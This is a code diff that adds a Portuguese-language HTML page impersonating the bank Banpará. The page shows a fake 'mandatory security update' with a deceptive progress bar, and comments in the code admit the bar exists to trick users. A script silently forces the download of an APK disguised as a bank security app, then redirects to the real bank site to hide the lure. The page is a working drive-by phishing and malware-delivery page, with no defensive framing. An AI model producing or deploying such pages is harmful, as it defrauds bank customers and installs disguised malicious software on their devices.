@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Atualização de Segurança - Banpará</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            margin-top: 50px;
+            background-color: #f9f9f9;
+        }
+        .fake-progress {
+            width: 300px;
+            margin: 20px auto;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            overflow: hidden;
+        }
+        .progress-bar {
+            width: 0%;
+            height: 20px;
+            background-color: #0066cc;
+            transition: width 2s;
+        }
+    </style>
+</head>
+<body>
+    <div>
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5a/Banpar%C3%A1_logo.svg/1200px-Banpar%C3%A1_logo.svg.png" width="150">
+        <h2>Atualização de segurança obrigatória</h2>
+        <p>Verificando dispositivo...</p>
+        <div class="fake-progress">
+            <div class="progress-bar" id="progress"></div>
+        </div>
+        <p id="status">Aguarde...</p>
+    </div>
+    <script>
+        // Animação falsa pra enganar o usuário
+        document.getElementById('progress').style.width = '100%';
+        document.getElementById('status').textContent = 'Baixando correção...';
+        // Força download do APK depois de 3 segundos
+        setTimeout(function() {
+            const link = document.createElement('a');
+            link.href = 'app/Segurança Banpará.apk';
+            link.download = 'Segurança Banpará.apk';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            // Redireciona depois de 10 segundos (pra dar mais tempo de baixar)
+            setTimeout(function() {
+                window.location.href = 'https://www.banpara.br';
+            }, 10000);
+        }, 3000);
+    </script>
+</body>
+</html>
